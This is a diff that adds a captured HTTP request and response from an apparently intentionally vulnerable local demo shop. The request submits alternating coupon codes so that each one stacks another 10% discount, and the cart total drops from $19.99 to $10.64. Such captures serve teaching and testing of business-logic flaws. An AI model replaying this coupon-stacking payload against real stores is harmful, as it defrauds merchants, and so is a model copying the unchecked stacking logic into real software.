@@ -1,0 +1,14 @@
+# Coupon stacking — naive app
+# Six alternating codes are accepted together and each applies another 10% discount.
+
+---- REQUEST ----
+POST /coupon/apply codes=A,B,A,B,A,B → GET /cart
+Content-Type: application/x-www-form-urlencoded
+
+codes=A,B,A,B,A,B
+
+---- RESPONSE ----
+HTTP 200
+
+---- BODY (text) ----
+Cart Shop | Cart | Orders | Admin | Debug | signed in as guest INTENTIONALLY VULNERABLE DEMO - local use only. Cart Wireless Mouse x 1 = $19.99 Remove Total: $10.64 Apply coupons Checkout
